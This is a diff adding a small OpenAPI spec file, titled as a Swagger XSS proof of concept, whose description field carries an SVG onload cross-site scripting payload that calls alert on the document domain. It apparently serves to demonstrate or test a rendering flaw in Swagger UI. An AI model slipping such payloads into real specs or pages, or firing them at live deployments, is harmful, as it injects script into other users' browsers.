@@ -1,0 +1,9 @@
+{
+  "openapi": "3.0.0",
+  "info": {
+    "title": "Swagger XSS PoC",
+    "version": "1.0",
+    "description": "<svg/onload=alert(document.domain)>"
+  },
+  "paths": {}
+}
